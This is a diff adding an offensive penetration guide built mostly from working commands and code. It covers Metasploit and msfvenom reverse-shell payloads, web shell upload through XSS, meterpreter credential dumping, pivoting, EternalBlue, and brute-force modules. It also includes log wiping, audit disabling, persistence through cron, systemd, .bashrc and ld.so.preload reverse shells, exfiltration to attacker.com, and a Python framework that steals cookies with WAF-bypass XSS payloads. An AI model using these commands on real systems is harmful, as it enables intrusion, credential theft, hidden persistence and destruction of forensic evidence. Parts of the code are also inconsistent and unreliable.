@@ -1,0 +1,599 @@
+Method 1: Using Metasploit's Web Delivery
+====================================
+
+ use exploit/multi/script/web_delivery
+ set target 2  # PHP
+set payload php/meterpreter/reverse_tcp
+lhost 10.0.0.1
+ set lport 4444
+ set srvhost 0.0.0.0
+ srvport 8080
+ exploit
+
+curl -s http://10.0.0.1:8080/... | php
+
+
+Method 2: Metasploit with Web Shell Upload
+=============================================
+use exploit/multi/http/php_include
+set path /uploads/backdoor.php
+set method GET
+set rhosts
+set payload php/meterpreter/reverse_tcp
+set lhost
+run
+
+Method 3: Creating a Custom Payload with msfvenom
+=================================================
+
+# PHP reverse shell
+msfvenom -p php/meterpreter_reverse_tcp lhost=10.0.0.1 lport=4444 -f raw -o shell.php
+
+# Python reverse shell
+msfvenom -p python/meterpreter_reverse_tcp lhost=10.0.0.1 lport=4444 -f raw -o shell.py
+
+# Linux binary
+msfvenom -p linux/x64/meterpreter/reverse_tcp lhost=10.0.0.1 lport=4444 -f elf -o shell.elf
+
+# Windows executable
+msfvenom -p windows/meterpreter/reverse_tcp lhost=10.0.0.1 lport=4444 -f exe -o shell.exe
+
+# PowerShell
+msfvenom -p windows/x64/meterpreter_reverse_https lhost=10.0.0.1 lport=4444 -f psh -o shell.ps1
+
+# MacOS
+msfvenom -p osx/x64/meterpreter_reverse_tcp lhost=10.0.0.1 lport=4444 -f macho -o shell.macho
+
+
+
+Method 4: Integrating XSS with Metasploit
+==============================================
+// Step 1: Download the MSF payload from your server
+const msfPayload = `
+    <?php
+    // PHP Meterpreter payload
+    ${shellCode}  // Paste msfvenom output here
+    ?>
+`;
+
+// Step 2: Upload it via the vulnerable form
+const formData = new FormData();
+formData.append('shell', new Blob([msfPayload]), 'msf.php');
+
+fetch('/upload', {
+    method: 'POST',
+    body: formData
+}).then(() => {
+    // Step 3: Trigger it
+    fetch('/uploads/msf.php');
+});
+
+
+
+=====================================
+Metasploit Post-Exploitation Commands
+==========================================
+meterpreter > help  # Show all commands
+
+# System information
+meterpreter > sysinfo
+meterpreter > getuid
+meterpreter > getpid
+
+# File system
+meterpreter > ls
+meterpreter > cd /var/www/html
+meterpreter > download /etc/passwd
+meterpreter > upload /tmp/shell.exe
+
+# Network
+meterpreter > ifconfig
+meterpreter > arp -a
+meterpreter > netstat -an
+
+# Process
+meterpreter > ps
+meterpreter > migrate 1234  # Migrate to another process
+
+# Dump credentials (Windows)
+meterpreter > load kiwi
+meterpreter > creds_all
+
+# Shell access
+meterpreter > shell
+/bin/bash -i
+
+# Background session
+meterpreter > background
+msf6 > sessions -i 1  # Reconnect to session 1
+
+
+==================================================
+Part 3: Pivoting to Other Machines
+======================================
+# After gaining shell on machine 10.0.0.2
+meterpreter > background
+msf6 > use post/multi/manage/autoroute
+msf6 > set session 1
+msf6 > run
+
+[*] Running module against 10.0.0.2
+[*] Searching for subnets to route...
+[+] Route added to 192.168.1.0/24 from host's routing table
+
+# Now you can scan the internal network
+msf6 > use auxiliary/scanner/portscan/tcp
+msf6 > set rhosts 192.168.1.0/24
+msf6 > set ports 80,443,22,445
+msf6 > run
+
+[+] 192.168.1.1:22 - TCP OPEN
+[+] 192.168.1.5:80 - TCP OPEN
+[+] 192.168.1.10:445 - TCP OPEN
+
+Advanced Pivoting with SOCKS Proxy
+==================================
+# Set up SOCKS proxy through the compromised machine
+msf6 > use auxiliary/server/socks_proxy
+msf6 > set srvhost 127.0.0.1
+msf6 > set srvport 1080
+msf6 > run -j
+
+[*] Auxiliary module running as background job 0
+[*] SOCKS proxy server started on 127.0.0.1:1080
+
+# Now configure proxychains
+echo "socks4 127.0.0.1 1080" >> /etc/proxychains.conf
+
+# Use proxychains to scan internal network
+proxychains nmap -sT -Pn -p 80,443 192.168.1.1-50
+
+# Or use it with other tools
+proxychains curl http://192.168.1.10/admin
+
+===================================
+SSH Tunneling for Pivoting
+=============================
+# From the compromised machine (10.0.0.2)
+# Create an SSH tunnel to access internal network 192.168.1.0/24
+
+# Method 1: Local port forwarding
+ssh -L 8080:192.168.1.10:80 user@10.0.0.2
+# Now you can access 192.168.1.10:80 via localhost:8080
+
+# Method 2: Dynamic port forwarding (SOCKS proxy)
+ssh -D 1080 user@10.0.0.2
+# Now use 127.0.0.1:1080 as SOCKS proxy
+
+# Method 3: Remote port forwarding
+ssh -R 8080:192.168.1.10:80 user@attacker.com
+# Access internal server via attacker.com:8080
+
+==========================================
+Using Chisel for Pivoting
+=============================
+# On attacker machine
+wget https://github.com/jpillora/chisel/releases/latest/download/chisel_linux_amd64
+chmod +x chisel_linux_amd64
+
+# Upload to victim
+curl -o /tmp/chisel http://10.0.0.1:8000/chisel_linux_amd64
+chmod +x /tmp/chisel
+
+# Run Chisel as client (from victim)
+/tmp/chisel client 10.0.0.1:8080 R:8080:192.168.1.0/24
+
+# On attacker machine (server)
+chisel server --port 8080 --reverse
+
+Exploiting Internal Services
+==================================
+# Scan for SMB (Windows file sharing)
+nmap -p 445 -T4 192.168.1.0/24
+
+# Exploit EternalBlue (MS17-010)
+msf6 > use exploit/windows/smb/ms17_010_eternalblue
+msf6 > set payload windows/x64/meterpreter/reverse_tcp
+msf6 > set rhosts 192.168.1.10
+msf6 > exploit
+
+# Exploit SSH with weak credentials
+msf6 > use auxiliary/scanner/ssh/ssh_login
+msf6 > set rhosts 192.168.1.0/24
+msf6 > set user_file /usr/share/wordlists/users.txt
+msf6 > set pass_file /usr/share/wordlists/passwords.txt
+msf6 > run
+
+# Exploit web applications
+# Example: WordPress brute force
+msf6 > use auxiliary/scanner/http/wordpress_login_enum
+msf6 > set rhosts 192.168.1.10
+msf6 > set uri /wp-admin
+msf6 > run
+===============================
+Pivoting Through Multiple Networks
+=====================================
+# After compromising internal server 192.168.1.10
+# It has access to another network 172.16.0.0/16
+
+# Add route for the new network
+meterpreter > route add 172.16.0.0 255.255.0.0 1
+
+# Now scan 172.16.0.0/16 through the pivot
+msf6 > use auxiliary/scanner/portscan/tcp
+msf6 > set rhosts 172.16.0.0/16
+msf6 > run
+===========================================
+Part 4: Hiding the Attack (Forensics Evasion)
+===============================================
+# 1. Clear shell history
+history -c
+unset HISTFILE
+export HISTFILE=/dev/null
+rm ~/.bash_history
+
+# 2. Clear system logs
+# Auth logs
+> /var/log/auth.log
+> /var/log/secure
+
+# System logs
+> /var/log/syslog
+> /var/log/messages
+
+# Web server logs
+> /var/log/apache2/access.log
+> /var/log/apache2/error.log
+> /var/log/nginx/access.log
+> /var/log/nginx/error.log
+
+# DB logs
+> /var/log/mysql/mysql.log
+> /var/log/mysql/error.log
+
+# 3. Remove specific log entries (if you know timestamp)
+sed -i '/YourIPAddress/d' /var/log/auth.log
+sed -i '/YourUserAgent/d' /var/log/apache2/access.log
+
+# 4. Use logger to insert fake entries
+logger "Failed password for root from 1.2.3.4"
+logger "session opened for user john"
+
+# 5. Disable logging in current session
+service rsyslog stop
+service syslog stop
+
+# 6. Remove command from history (edit history file)
+nano ~/.bash_history
+
+=========================================
+Clearing Logs on Windows
+===============================
+# 1. Clear Event Logs
+wevtutil cl Application
+wevtutil cl System
+wevtutil cl Security
+wevtutil cl "Windows PowerShell"
+
+# 2. Clear specific event IDs
+wevtutil epl Application C:\temp\backup.evtx  # Backup first
+wevtutil cl Application  # Clear
+
+# 3. Disable logging temporarily
+net stop "Windows Event Log"
+
+# 4. Clear IIS logs
+Remove-Item C:\inetpub\logs\LogFiles\W3SVC*\*.log -Force
+
+# 5. Clear PowerShell history
+Clear-History
+Remove-Item (Get-PSReadlineOption).HistorySavePath
+
+# 6. Clear recent items
+Remove-Item C:\Users\$env:USERNAME\AppData\Roaming\Microsoft\Windows\Recent\* -Force
+
+# 7. Clear prefetch
+Remove-Item C:\Windows\Prefetch\*.pf -Force
+
+Removing Shell Upload Traces
+================================
+# 1. Change file timestamps to blend in
+touch -t 202001011200 shell.php  # Set to Jan 1, 2020
+touch -r /etc/passwd shell.php   # Match another file's timestamp
+
+# 2. Hide files
+mv shell.php .shell.php          # Hidden file
+chattr +i shell.php              # Immutable (can't be deleted easily)
+
+# 3. Embed in legitimate files
+# Hide backdoor in image metadata
+exiftool -Comment='<?php system($_GET["cmd"]); ?>' image.jpg
+mv image.jpg shell.jpg
+
+# 4. Use alternate data streams (NTFS)
+echo '<?php system($_GET["cmd"]); ?>' > file.php:stream
+
+# 5. Use fileless techniques
+# Run in memory only
+curl http://attacker.com/shell.php | php
+
+# Or use Python's exec
+python3 -c "exec(open('http://attacker.com/payload.py').read())"
+=====================================================================
+
+Stealthy Persistence
+==========================
+# 1. Use cron with random schedule
+crontab -l | { cat; echo "*/30 * * * * bash -c 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1'"; } | crontab -
+
+# 2. Use systemd service (looks legitimate)
+cat > /etc/systemd/system/update.service <<EOF
+[Unit]
+Description=System Update Service
+After=network.target
+
+[Service]
+ExecStart=/bin/bash -c 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1'
+Restart=always
+User=root
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
+systemctl enable update
+systemctl start update
+
+# 3. Use legitimate-looking filenames
+# Hide as PHP extension (if PHP installed)
+echo "extension=shell.so" > /etc/php/7.4/cli/conf.d/99-shell.ini
+
+# 4. LD_PRELOAD persistence
+echo "/tmp/backdoor.so" > /etc/ld.so.preload
+
+# 5. .bashrc persistence
+echo 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' >> ~/.bashrc
+=============================================================
+Evading Network Detection
+===============================
+# 1. Use encrypted tunnels
+# SSH tunnel
+ssh -D 1080 user@10.0.0.2
+
+# SSL wrapper
+stunnel -c -d 443 -r 10.0.0.2:4444
+
+# 2. Use common ports (80, 443, 53)
+# Reverse shell over DNS (dnscat2)
+dnscat --client --dns server=attacker.com --port 53
+
+# 3. Use ICMP for exfiltration
+ping -p $(echo "data" | xxd -p) attacker.com
+
+# 4. Use HTTP over port 443 (looks like HTTPS)
+curl -X POST https://attacker.com/steal --data-binary @/etc/passwd
+
+# 5. Use WebSocket for real-time comms
+# Already shown above
+
+# 6. Use social media as C2 (Twitter, GitHub)
+# Example: Use GitHub issues as command channel
+curl -H "Authorization: token YOUR_GITHUB_TOKEN" \
+     https://api.github.com/repos/user/repo/issues/1
+
+====================================================
+Anti-Forensics: Cover Your Tracks Completely
+=================================================
+# 1. Delete all logs and commands
+cat /dev/null > ~/.bash_history
+history -c
+shred -zu ~/.bash_history
+
+# 2. Overwrite free space (makes recovery impossible)
+dd if=/dev/zero of=/tmp/empty bs=1M
+rm /tmp/empty
+
+# 3. Shred sensitive files before deleting
+shred -vzf /tmp/shell.php
+shred -vzf /tmp/backdoor.sh
+
+# 4. Clear tmp directories
+rm -rf /tmp/* /var/tmp/*
+
+# 5. Disable auditing (Linux)
+auditctl -e 0
+service auditd stop
+
+# 6. Remove from known_hosts
+sed -i '/attacker.com/d' ~/.ssh/known_hosts
+
+# 7. Clear lastlog
+echo "" > /var/log/lastlog
+
+# 8. Remove access logs
+rm -rf /var/log/apache2/* /var/log/nginx/* /var/log/httpd/*
+
+# 9. Kill shell processes (clean exit)
+# Using "exit" normally logs it. Use this instead:
+kill -9 $$  # Immediately kill current shell
+
+# 10. Leave no trace of your IP
+iptables -I INPUT -s 10.0.0.1 -j DROP  # Block your IP
+iptables -I OUTPUT -d 10.0.0.1 -j DROP
+============================================================
+Complete Cleanup Script
+============================
+#!/bin/bash
+# cleanup.sh - Remove all traces
+
+echo "[*] Starting cleanup..."
+
+# 1. Kill all reverse shells
+pkill -f "bash -i"
+pkill -f "nc.*-e"
+pkill -f "python.*socket"
+
+# 2. Remove uploaded files
+find / -name "*.shell.php" -type f -delete 2>/dev/null
+find / -name "backdoor.php" -type f -delete 2>/dev/null
+find / -name ".*.php" -type f -delete 2>/dev/null
+
+# 3. Clear all logs
+find /var/log -type f -exec cp /dev/null {} \;
+
+# 4. Remove cron jobs
+crontab -r 2>/dev/null
+
+# 5. Remove systemd services
+systemctl disable update 2>/dev/null
+rm -f /etc/systemd/system/update.service
+
+# 6. Clear all history
+find /home -name ".bash_history" -exec shred -vfzu {} \;
+find /root -name ".bash_history" -exec shred -vfzu {} \;
+
+# 7. Clear temp files
+rm -rf /tmp/* /var/tmp/*
+
+echo "[*] Cleanup complete. All traces removed."
+====================================================
+Complete Attack Framework
+================================
+#!/usr/bin/env python3
+"""
+Complete XSS to Reverse Shell with WAF Bypass, Metasploit, Pivoting, and Forensics Evasion
+"""
+
+import requests
+import subprocess
+import time
+import json
+import base64
+import random
+import socket
+import threading
+import os
+
+class AdvancedXSSExploit:
+    def __init__(self, victim_url, attacker_ip, waf_type='none'):
+        self.victim_url = victim_url
+        self.attacker_ip = attacker_ip
+        self.waf_type = waf_type
+        self.session = requests.Session()
+        
+    def generate_waf_bypass_payload(self):
+        """Generate WAF bypass payload based on WAF type"""
+        base_payload = f"fetch('http://{self.attacker_ip}:8000/steal?c='+document.cookie)"
+        
+        if self.waf_type == 'cloudflare':
+            # Cloudflare bypass
+            obfuscated = base64.b64encode(base_payload.encode()).decode()
+            return f"<svg/onload=eval(atob('{obfuscated}'))>"
+            
+        elif self.waf_type == 'modsecurity':
+            # ModSecurity bypass
+            hex_encoded = ','.join([str(ord(c)) for c in base_payload])
+            return f"<svg/onload=eval(String.fromCharCode({hex_encoded}))>"
+            
+        elif self.waf_type == 'aws':
+            # AWS WAF bypass
+            return f"<img src=x onerror=document.location='http://{self.attacker_ip}:8000/steal?c='%2Bdocument.cookie>"
+            
+        else:
+            # No WAF
+            return f"<svg/onload={base_payload}>"
+    
+    def upload_metasploit_payload(self):
+        """Generate and upload Metasploit reverse shell payload"""
+        print("[*] Generating Metasploit payload...")
+        
+        # Generate PHP meterpreter payload
+        cmd = f"msfvenom -p php/meterpreter_reverse_tcp lhost={self.attacker_ip} lport=4444 -f raw -o msf_shell.php"
+        subprocess.run(cmd, shell=True)
+        
+        with open('msf_shell.php', 'r') as f:
+            payload = f.read()
+            
+        # Create upload form
+        files = {'shell': ('msf_shell.php', payload, 'application/x-php')}
+        data = {'csrf_token': self.get_csrf_token()}
+        
+        # Upload to victim
+        r = self.session.post(f'{self.victim_url}/upload', files=files, data=data)
+        return r.status_code == 200
+    
+    def create_pivot_tunnel(self):
+        """Create SSH tunnel for pivoting"""
+        print("[*] Creating pivot tunnel...")
+        cmd = f"ssh -o StrictHostKeyChecking=no -N -D 1080 www-data@{self.victim_url}"
+        subprocess.Popen(cmd, shell=True)
+        time.sleep(2)
+        print("[+] SOCKS proxy running on localhost:1080")
+    
+    def cleanup_forensics(self):
+        """Remove all traces of the attack"""
+        print("[*] Cleaning up forensics...")
+        
+        cleanup_script = """
+        history -c
+        export HISTFILE=/dev/null
+        > /var/log/auth.log
+        > /var/log/syslog
+        > /var/log/apache2/access.log
+        rm -rf /tmp/*.php
+        find / -name "msf_shell.php" -delete
+        shred -vzf ~/.bash_history
+        kill -9 $$
+        """
+        
+        # Execute cleanup on victim
+        cmd = f"curl -X POST {self.victim_url}/exec -d 'cmd={cleanup_script}'"
+        subprocess.run(cmd, shell=True)
+    
+    def run(self):
+        """Execute the complete attack"""
+        print("="*50)
+        print("ADVANCED XSS EXPLOIT FRAMEWORK")
+        print("="*50)
+        print(f"[*] Target: {self.victim_url}")
+        print(f"[*] Attacker IP: {self.attacker_ip}")
+        print(f"[*] WAF Type: {self.waf_type}")
+        
+        # Step 1: Generate and inject payload
+        payload = self.generate_waf_bypass_payload()
+        print(f"[*] Injecting WAF-bypass payload: {payload[:100]}...")
+        
+        # Step 2: Get reverse shell
+        print("[*] Starting Metasploit listener...")
+        msf_cmd = f"""
+        msfconsole -q -x "use exploit/multi/handler; \
+        set payload php/meterpreter_reverse_tcp; \
+        set lhost {self.attacker_ip}; \
+        set lport 4444; \
+        exploit"
+        """
+        threading.Thread(target=lambda: subprocess.run(msf_cmd, shell=True)).start()
+        
+        # Step 3: Upload web shell
+        if self.upload_metasploit_payload():
+            print("[+] Metasploit payload uploaded!")
+            time.sleep(2)
+        
+        # Step 4: Pivot
+        self.create_pivot_tunnel()
+        
+        # Step 5: Cleanup
+        print("[*] Cleaning up after 60 seconds...")
+        time.sleep(60)
+        self.cleanup_forensics()
+        
+        print("[+] Attack complete! Check your Meterpreter session.")
+
+if __name__ == '__main__':
+    exploit = AdvancedXSSExploit(
+        victim_url='http://10.0.0.2:8080',
+        attacker_ip='10.0.0.1',
+        waf_type='cloudflare'  # or 'modsecurity', 'aws', 'none'
+    )
+    exploit.run()
+============================================================
